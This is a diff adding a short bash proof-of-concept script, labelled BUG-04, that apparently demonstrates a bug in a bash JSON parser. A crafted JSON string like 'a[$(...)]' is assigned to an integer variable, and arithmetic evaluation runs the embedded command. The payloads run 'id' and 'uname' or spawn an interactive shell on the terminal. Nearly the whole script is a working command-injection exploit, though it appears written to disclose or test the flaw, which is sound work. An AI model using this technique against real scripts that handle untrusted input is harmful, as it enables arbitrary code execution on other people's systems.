@@ -1,0 +1,22 @@
+#!/usr/bin/env bash
+# BUG-04 - a parsed VALUE run through an integer or index context executes code.
+# No shadowing and no earlier number parse. The attacker controls a normal string
+# value, and the consumer does the usual thing people do with a number from JSON.
+JP=${JP:-./json-parse.bash}
+. "$JP" || exit 1
+
+# \" is how a double quote is written inside the JSON string. json-parse turns it
+# back into a real " before the (buggy) integer assignment evaluates it.
+if [[ $1 == --interactive && -t 0 ]]; then
+	val='a[$(bash -i <>/dev/tty >&0 2>&0)]'
+else
+	val='a[$(bash -c \"echo; echo [+] shell from a parsed VALUE in an int context; id; uname -sm\" >&2)]'
+fi
+
+# attacker sends an array whose only element is that string
+json-parse <<< "[\"$val\"]"
+
+# consumer treats the first element as a number, the natural thing to do
+declare -i count
+count=${JSONREPLY[0]}          # integer assignment evaluates arithmetic -> runs $(...)
+echo "count=$count"
